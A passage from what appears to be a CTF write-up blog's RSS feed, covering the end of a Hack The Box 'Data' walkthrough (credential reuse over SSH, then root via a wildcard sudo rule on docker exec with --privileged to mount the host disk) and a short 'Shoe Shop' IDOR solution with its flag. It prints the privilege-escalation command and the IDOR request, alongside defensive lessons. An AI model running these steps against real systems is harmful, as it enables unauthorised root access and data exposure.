+&lt;/h3&gt;&lt;p&gt;The same credentials were valid for SSH, yielding a shell as &lt;code&gt;boris&lt;/code&gt; on the host.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/data/img-12.png"
+width="1658"
+height="807"
+srcset="https://rizzykun.github.io/p/data/img-12_hu_4f7720cd539500eb.png 480w, https://rizzykun.github.io/p/data/img-12_hu_8e58d375759c8cc5.png 1024w, https://rizzykun.github.io/p/data/img-12.png 1658w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Figure 12"
+class="gallery-image"
+data-flex-grow="205"
+data-flex-basis="493px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Figure 12 — Initial access: authenticated SSH session as &lt;code&gt;boris&lt;/code&gt; on host &lt;code&gt;data&lt;/code&gt;.&lt;/strong&gt;&lt;/p&gt;
+&lt;hr&gt;
+&lt;h2 id="privilege-escalation"&gt;&lt;a href="#privilege-escalation" class="header-anchor"&gt;&lt;/a&gt;Privilege Escalation
+&lt;/h2&gt;&lt;h3 id="sudo-misconfiguration"&gt;&lt;a href="#sudo-misconfiguration" class="header-anchor"&gt;&lt;/a&gt;Sudo misconfiguration
+&lt;/h3&gt;&lt;p&gt;Enumeration of &lt;code&gt;boris&lt;/code&gt;&amp;rsquo;s sudo rights revealed a single, highly permissive rule:&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;span class="lnt"&gt;2
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-fallback" data-lang="fallback"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;User boris may run the following commands on localhost:
+&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; (root) NOPASSWD: /snap/bin/docker exec *
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;The wildcard after &lt;code&gt;exec&lt;/code&gt; allows &lt;strong&gt;any&lt;/strong&gt; arguments, including &lt;code&gt;docker exec&lt;/code&gt;&amp;rsquo;s &lt;code&gt;--privileged&lt;/code&gt; flag.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/data/img-13.png"
+width="1658"
+height="807"
+srcset="https://rizzykun.github.io/p/data/img-13_hu_b400b2b5f6de55ef.png 480w, https://rizzykun.github.io/p/data/img-13_hu_77e13f780f9e320b.png 1024w, https://rizzykun.github.io/p/data/img-13.png 1658w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Figure 13"
+class="gallery-image"
+data-flex-grow="205"
+data-flex-basis="493px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Figure 13 — &lt;code&gt;sudo -l&lt;/code&gt; shows &lt;code&gt;NOPASSWD: /snap/bin/docker exec *&lt;/code&gt;; the Grafana container ID is recovered from its cgroup.&lt;/strong&gt;&lt;/p&gt;
+&lt;p&gt;The running Grafana container was identified from the &lt;code&gt;grafana-server&lt;/code&gt; process cgroup, yielding container ID &lt;code&gt;e6ff5b1cbc85cdb2157879161e42a08c1062da655f5a6b7e24488342339d4b81&lt;/code&gt;.&lt;/p&gt;
+&lt;h3 id="abusing-docker-exec---privileged"&gt;&lt;a href="#abusing-docker-exec---privileged" class="header-anchor"&gt;&lt;/a&gt;Abusing &lt;code&gt;docker exec --privileged&lt;/code&gt;
+&lt;/h3&gt;&lt;p&gt;Because the sudo rule matches arbitrary trailing arguments, the privileged flag is accepted:&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;span class="lnt"&gt;2
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;sudo /snap/bin/docker &lt;span class="nb"&gt;exec&lt;/span&gt; -u &lt;span class="m"&gt;0&lt;/span&gt; --privileged &amp;lt;CID&amp;gt; &lt;span class="se"&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; sh -c &lt;span class="s1"&gt;&amp;#39;mkdir -p /mnt/host; mount /dev/sda1 /mnt/host; cat /mnt/host/root/root.txt&amp;#39;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;Inside the privileged container, &lt;code&gt;uid=0(root)&lt;/code&gt; was obtained and the host block device &lt;code&gt;/dev/sda1&lt;/code&gt; was visible. Mounting it exposed the host filesystem. The full privileged execution and flag retrieval are documented in the Root Flag section.&lt;/p&gt;
+&lt;hr&gt;
+&lt;h2 id="user-flag"&gt;&lt;a href="#user-flag" class="header-anchor"&gt;&lt;/a&gt;User Flag
+&lt;/h2&gt;&lt;p&gt;After authenticating as &lt;code&gt;boris&lt;/code&gt;, the user flag was read from the home directory:&lt;/p&gt;
+&lt;div class="highlight"&gt;&lt;div class="chroma"&gt;
+&lt;table class="lntable"&gt;&lt;tr&gt;&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code&gt;&lt;span class="lnt"&gt;1
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td class="lntd"&gt;
+&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;ssh boris@10.129.234.47 &lt;span class="s1"&gt;&amp;#39;ls -l ~/user.txt; cat ~/user.txt&amp;#39;&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;The value is blacked out in Figure 14 and is not repeated here.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/data/img-14.png"
+width="1658"
+height="807"
+srcset="https://rizzykun.github.io/p/data/img-14_hu_914b9d7c2a5ed9e2.png 480w, https://rizzykun.github.io/p/data/img-14_hu_3748a85b791f13be.png 1024w, https://rizzykun.github.io/p/data/img-14.png 1658w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Figure 14"
+class="gallery-image"
+data-flex-grow="205"
+data-flex-basis="493px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Figure 14 — User flag retrieved from &lt;code&gt;/home/boris/user.txt&lt;/code&gt;; the flag is blacked out.&lt;/strong&gt;&lt;/p&gt;
+&lt;hr&gt;
+&lt;h2 id="rootsystem-flag"&gt;&lt;a href="#rootsystem-flag" class="header-anchor"&gt;&lt;/a&gt;Root/System Flag
+&lt;/h2&gt;&lt;p&gt;The host filesystem mounted from &lt;code&gt;/dev/sda1&lt;/code&gt; exposed &lt;code&gt;/root/root.txt&lt;/code&gt;:&lt;/p&gt;
+&lt;p&gt;The value is blacked out in Figure 15 and is not repeated here.&lt;/p&gt;
+&lt;p&gt;Both flags were submitted and accepted by the platform (&lt;code&gt;Data user is now owned&lt;/code&gt;, &lt;code&gt;Data root is now owned&lt;/code&gt;, &lt;code&gt;machine_pwned: true&lt;/code&gt;).&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/data/img-15.png"
+width="1658"
+height="807"
+srcset="https://rizzykun.github.io/p/data/img-15_hu_363d9748eb47ea1c.png 480w, https://rizzykun.github.io/p/data/img-15_hu_4ea2725cf8cb6a9a.png 1024w, https://rizzykun.github.io/p/data/img-15.png 1658w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Figure 15"
+class="gallery-image"
+data-flex-grow="205"
+data-flex-basis="493px"
+&gt;
+&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Figure 15 — Privileged container execution, host disk mount, and root flag retrieval (flag blacked out).&lt;/strong&gt;&lt;/p&gt;
+&lt;hr&gt;
+&lt;h2 id="lessons-learned"&gt;&lt;a href="#lessons-learned" class="header-anchor"&gt;&lt;/a&gt;Lessons Learned
+&lt;/h2&gt;&lt;ol&gt;
+&lt;li&gt;&lt;strong&gt;Patch internet-facing monitoring tools.&lt;/strong&gt; Grafana 8.0.0 is vulnerable to an unauthenticated file-read primitive. Monitoring dashboards are frequently exposed and must be patched and network-restricted.&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;Protect secret stores.&lt;/strong&gt; Grafana&amp;rsquo;s SQLite database contains password hashes and salts. File-read vulnerabilities must be treated as credential compromise.&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;Never reuse secrets across services.&lt;/strong&gt; The cracked Grafana password also unlocked SSH, widening a single application-level compromise into host access.&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;Enforce strong passwords.&lt;/strong&gt; The account password (&lt;code&gt;[REDACTED]&lt;/code&gt;) fell to a standard common-password list. Long, unique passphrases and MFA would have prevented reuse of the hash.&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;Avoid wildcard sudo rules.&lt;/strong&gt; &lt;code&gt;NOPASSWD: /snap/bin/docker exec *&lt;/code&gt; is effectively root: &lt;code&gt;docker exec&lt;/code&gt; supports &lt;code&gt;--privileged&lt;/code&gt;, and the wildcard permits it. Container administrative rights should never be delegated with a wildcard.&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;Do not run containers privileged unnecessarily.&lt;/strong&gt; The Grafana container exposed host block devices, enabling full host takeover once code execution inside the container was possible.&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;Defence in depth.&lt;/strong&gt; Strong credentials, least-privilege sudo, and non-privileged containers would each have broken this chain independently.&lt;/li&gt;
+&lt;/ol&gt;
+&lt;hr&gt;
+&lt;h2 id="references"&gt;&lt;a href="#references" class="header-anchor"&gt;&lt;/a&gt;References
+&lt;/h2&gt;&lt;ul&gt;
+&lt;li&gt;NVD — CVE-2021-43798: &lt;a class="link" href="https://nvd.nist.gov/vuln/detail/CVE-2021-43798" target="_blank" rel="noopener"
+&gt;https://nvd.nist.gov/vuln/detail/CVE-2021-43798&lt;/a&gt;&lt;/li&gt;
+&lt;li&gt;Grafana security advisory — path traversal in plugin assets&lt;/li&gt;
+&lt;li&gt;Hashcat hash mode 10900 — PBKDF2-HMAC-SHA256&lt;/li&gt;
+&lt;li&gt;Hack The Box — Data machine profile&lt;/li&gt;
+&lt;/ul&gt;</description></item><item><title>WHY CTF 2025: Shoe Shop</title><link>https://rizzykun.github.io/p/web-shoe-shop/</link><pubDate>Mon, 25 Aug 2025 09:14:47 +0000</pubDate><guid>https://rizzykun.github.io/p/web-shoe-shop/</guid><description>&lt;img src="https://rizzykun.github.io/p/web-shoe-shop/shoeshop.png" alt="Featured image of post WHY CTF 2025: Shoe Shop" /&gt;&lt;h2 id="-description"&gt;&lt;a href="#-description" class="header-anchor"&gt;&lt;/a&gt;📝 Description
+&lt;/h2&gt;&lt;p&gt;We just launched a brand-new &lt;a class="link" href="https://shoe-shop-1.ctf.zone/" target="_blank" rel="noopener"
+&gt;shoe store&lt;/a&gt; to sell some fancy kicks.
+Unfortunately, the admin beat us to it and already snagged the &lt;strong&gt;exclusive pair&lt;/strong&gt; in his cart. 👟✨
+But hey—feel free to explore the shop, try out the cart, and see what you can uncover.&lt;/p&gt;
+&lt;hr&gt;
+&lt;h2 id="-solution-walkthrough"&gt;&lt;a href="#-solution-walkthrough" class="header-anchor"&gt;&lt;/a&gt;💡 Solution Walkthrough
+&lt;/h2&gt;&lt;p&gt;We’re dealing with an online shoe store where you can:&lt;/p&gt;
+&lt;ul&gt;
+&lt;li&gt;
+&lt;p&gt;Sign up for an account&lt;/p&gt;
+&lt;/li&gt;
+&lt;li&gt;
+&lt;p&gt;Add items to your cart&lt;/p&gt;
+&lt;/li&gt;
+&lt;li&gt;
+&lt;p&gt;View your cart contents&lt;/p&gt;
+&lt;/li&gt;
+&lt;/ul&gt;
+&lt;p&gt;Pretty normal e-commerce flow, right? Or… is it? 👀&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/web-shoe-shop/shoeshop.png"
+width="1914"
+height="833"
+srcset="https://rizzykun.github.io/p/web-shoe-shop/shoeshop_hu_55998dba6b5a98a5.png 480w, https://rizzykun.github.io/p/web-shoe-shop/shoeshop_hu_5e5d7e6a3bfc6820.png 1024w, https://rizzykun.github.io/p/web-shoe-shop/shoeshop.png 1914w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+alt="Image1"
+class="gallery-image"
+data-flex-grow="229"
+data-flex-basis="551px"
+&gt;
+&lt;/p&gt;
+&lt;hr&gt;
+&lt;h3 id="-the-idor-moment"&gt;&lt;a href="#-the-idor-moment" class="header-anchor"&gt;&lt;/a&gt;🔓 The IDOR Moment
+&lt;/h3&gt;&lt;p&gt;While browsing the cart, something caught my eye…
+The URL looked like this:&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;page=cart&amp;amp;id=694&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;That &lt;code&gt;id&lt;/code&gt; parameter smells suspicious. What if we tweak it? 🤔&lt;/p&gt;
+&lt;p&gt;So let’s try checking &lt;strong&gt;id #1 cart&lt;/strong&gt;:&lt;/p&gt;
+&lt;p&gt;&lt;code&gt;https://shoe-shop-1.ctf.zone/index.php?page=cart&amp;amp;id=1&lt;/code&gt;&lt;/p&gt;
+&lt;p&gt;Bingo! 🎯 We just accessed another user’s cart. And guess who that is? Yep—the admin.&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://rizzykun.github.io/p/web-shoe-shop/shoeshop2.png"
+width="694"
+height="206"
+srcset="https://rizzykun.github.io/p/web-shoe-shop/shoeshop2_hu_d06fe4b611a99d65.png 480w, https://rizzykun.github.io/p/web-shoe-shop/shoeshop2.png 694w" sizes="(min-width: 1024px) 800px, 100vw"
+loading="lazy"
+decoding="async"
+class="gallery-image"
+data-flex-grow="336"
+data-flex-basis="808px"
+&gt;
+&lt;/p&gt;
+&lt;hr&gt;
+&lt;h3 id="-flag"&gt;&lt;a href="#-flag" class="header-anchor"&gt;&lt;/a&gt;🏁 Flag
+&lt;/h3&gt;&lt;p&gt;And there it is:
+&lt;code&gt;flag{00f34f9c417fcaa72b16f79d02d33099}&lt;/code&gt;&lt;/p&gt;
+&lt;hr&gt;
+&lt;p&gt;⚡Lesson learned: &lt;strong&gt;Always validate user access before showing sensitive data.&lt;/strong&gt;🚨&lt;/p&gt;</description></item></channel></rss>
